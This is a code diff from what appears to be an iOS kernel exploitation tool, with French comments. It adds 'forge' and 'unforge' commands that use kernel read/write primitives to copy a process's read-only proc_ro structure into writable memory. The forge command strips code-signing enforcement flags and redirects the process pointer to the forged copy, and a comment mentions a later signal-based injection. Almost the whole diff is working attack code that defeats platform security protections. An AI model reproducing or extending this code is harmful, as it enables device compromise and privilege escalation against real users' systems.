@@ -2241,6 +2241,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             BOOL trampExit = (strcmp(trampName, "_exit") == 0);
             BOOL trampUid0 = (strcmp(trampName, "uid0") == 0);
             BOOL trampSelftest = (strcmp(trampName, "selftest") == 0);
+            BOOL trampForge = (strcmp(trampName, "forge") == 0);
+            BOOL trampUnforge = (strcmp(trampName, "unforge") == 0);
             const char *cmdEnv = getenv("KRW_CMD");
             NSString *cmdPath = (cmdEnv && cmdEnv[0])
                 ? [NSString stringWithUTF8String:cmdEnv]
@@ -2505,6 +2507,107 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int proofOk = access("/var/tmp/T_uid0", F_OK) == 0;
                     [self writeRunLog:[NSString stringWithFormat:
                         @"S42_UID0_PROOF fd=%d exists=%d", fd, proofOk]];
+                }
+
+                ok = NO;
+            }
+
+            // ---------- forge : contrefacon du proc_ro ----------
+            // v248 : copie le proc_ro dans le catchmask (proc+0x390),
+            // efface CS_REQUIRE_LV|CS_ENFORCEMENT|CS_HARD des csflags,
+            // redirige proc->p_proc_ro.  Le catchmask des signaux >=26
+            // (offset >=0x68) n'est pas touche : l'injection v249 (signal
+            // 29+) reste valide.  Budget : ~32 ops (6 find + 1 ptr + 13
+            // read + ~10 write + 1 redir + 1 verif).
+            // unforge : restaure le pointeur original.
+            if ((trampForge || trampUnforge) && ok && dp) {
+                uint64_t proRoRaw = 0;
+                KRWStatus rRo = sR(dp + 0x18, &proRoRaw, 8); s42++;
+                uint64_t proRo = (rRo == KRWStatusOK) ? dec39(proRoRaw) : 0;
+
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_FORGE_PTR brut=%#llx decode=%#llx "
+                    @"pac=%d proc=%#llx ops=%d",
+                    proRoRaw, proRo,
+                    (proRoRaw != proRo) ? 1 : 0, dp, s42]];
+
+                uint64_t catchBase = dp + 0x390;
+
+                if (trampForge && safe(proRo)) {
+                    uint8_t proBuf[0x68];
+                    memset(proBuf, 0, sizeof(proBuf));
+                    for (unsigned qi = 0; qi < 13; qi++) {
+                        uint64_t qv = 0;
+                        if (sR(proRo + qi * 8, &qv, 8) == KRWStatusOK) {
+                            memcpy(proBuf + qi * 8, &qv, 8);
+                        }
+                        s42++;
+                    }
+
+                    uint32_t oldFlags = 0;
+                    memcpy(&oldFlags, proBuf + 0x24, 4);
+                    uint32_t newFlags = oldFlags
+                        & ~(0x2000U | 0x1000U | 0x10U);
+                    memcpy(proBuf + 0x24, &newFlags, 4);
+
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S42_FORGE_CSFLAGS ancien=%#x nouveau=%#x "
+                        @"catch=%#llx ops=%d",
+                        oldFlags, newFlags, catchBase, s42]];
+
+                    int wCount = 0;
+                    for (unsigned wi = 0; wi < 13; wi++) {
+                        uint64_t desired = 0;
+                        memcpy(&desired, proBuf + wi * 8, 8);
+                        if (desired == 0) continue;
+                        KRWStatus wrc = sW(catchBase + wi * 8, desired);
+                        s42++;
+                        wCount++;
+                        if (wrc != KRWStatusOK) {
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S42_FORGE_WR_FAIL qi=%u addr=%#llx "
+                                @"val=%#llx rc=%d",
+                                wi, catchBase + wi * 8, desired, wrc]];
+                        }
+                    }
+
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S42_FORGE_COPIE ecrit=%d catch=%#llx ops=%d",
+                        wCount, catchBase, s42]];
+
+                    int wRedir = sW(dp + 0x18, catchBase);
+                    (void)wRedir;
+                    s42++;
+
+                    uint64_t check = 0;
+                    sR(dp + 0x18, &check, 8); s42++;
+                    uint64_t checkDec = dec39(check);
+
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S42_FORGE_REDIR orig=%#llx cible=%#llx "
+                        @"relu=%#llx dec=%#llx ok=%d ops=%d",
+                        proRoRaw, catchBase, check, checkDec,
+                        (checkDec == catchBase) ? 1 : 0, s42]];
+                }
+
+                if (trampUnforge) {
+                    const char *origEnv = getenv("KRW_ORIG_PROC_RO");
+                    if (origEnv && origEnv[0]) {
+                        uint64_t origRaw = strtoull(origEnv, NULL, 0);
+                        int wRest = sW(dp + 0x18, origRaw);
+                        (void)wRest;
+                        s42++;
+                        uint64_t check = 0;
+                        sR(dp + 0x18, &check, 8); s42++;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S42_UNFORGE ecrit=%#llx relu=%#llx "
+                            @"ok=%d ops=%d",
+                            origRaw, check,
+                            (check == origRaw) ? 1 : 0, s42]];
+                    } else {
+                        [self writeRunLog:
+                            @"S42_UNFORGE SKIP: KRW_ORIG_PROC_RO absent"];
+                    }
                 }
 
                 ok = NO;
